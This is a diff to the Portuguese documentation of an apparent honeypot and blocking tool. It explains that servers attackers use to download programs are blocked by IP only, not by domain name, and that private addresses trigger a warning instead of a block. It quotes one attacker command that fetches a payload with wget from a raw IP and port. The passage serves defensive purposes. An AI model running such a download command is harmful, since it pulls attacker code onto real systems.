@@ -270,6 +270,13 @@ organização. Também pode querer dizer que essa máquina foi comprometida. As 
 pessoa, por isso o aviso aparece em **Inteligência** > **IOC** > **Whitelist** e na pastilha da barra
 de cima.
 
+**O servidor de onde o atacante manda descarregar também é bloqueado, mas só pelo IP.** Quando um
+atacante pede ao honeypot que descarregue um programa (por exemplo `wget http://91.240.165.44:48222/i`),
+esse endereço é infraestrutura dele: entra na lista a bloquear com as mesmas regras do atacante, e a
+descrição diz quem o pediu. Um nome (`http://exemplo.pt/…`) não se bloqueia daqui: os atacantes
+descarregam muitas vezes de alojamentos legítimos (GitHub, pastebin, CDNs), e bloquear o nome na
+firewall cortava-o à organização inteira. O URL fica no detalhe do ataque.
+
 **Os endereços privados e reservados nunca se bloqueiam, mas deixam um aviso.** Bloquear um `10.x`
 ou um `192.168.x` na firewall podia cortar a rede interna. Mas um ataque vindo de dentro é o que
 mais importa: ou uma máquina da casa foi comprometida, ou alguém de dentro anda a experimentar. Por
